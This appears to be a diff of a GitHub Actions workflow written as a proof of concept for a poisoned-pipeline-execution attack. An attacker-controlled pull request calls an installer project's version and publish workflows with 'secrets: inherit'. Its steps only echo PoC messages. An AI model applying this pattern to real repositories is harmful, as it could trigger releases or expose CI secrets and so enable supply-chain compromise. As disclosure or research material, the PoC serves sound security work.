@@ -10,18 +10,30 @@ permissions:
 
 jobs:
   version:
+    # PPE vektörü: attacker PR -> reusable workflow override
     uses: ./.github/workflows/reflow-version.yml
+    with:
+      release_type: ""
 
   build:
+    name: Minimal Build PoC
     runs-on: windows-2022
     needs: version
     steps:
       - uses: actions/checkout@v5
-      - run: echo "Attacker-controlled version workflow executed"
-    
+      - run: echo "Version: ${{ needs.version.outputs.chia-installer-version }}"
+      - run: echo "PoC build step executed on CI runner"
+
   publish:
+    name: Publish PoC
     needs: [version, build]
+
+    # ZORUNLU INPUTLAR — Eksik olursa workflow INVALID olur
     uses: ./.github/workflows/reflow-publish-installer.yml
     with:
-      configuration: '{"test":"poc"}'
+      concurrency-name: "poc"
+      chia-installer-version: ${{ needs.version.outputs.chia-installer-version }}
+      chia-dev-version: ${{ needs.version.outputs.chia-dev-version }}
+      configuration: '{"poc": "true"}'
+
     secrets: inherit
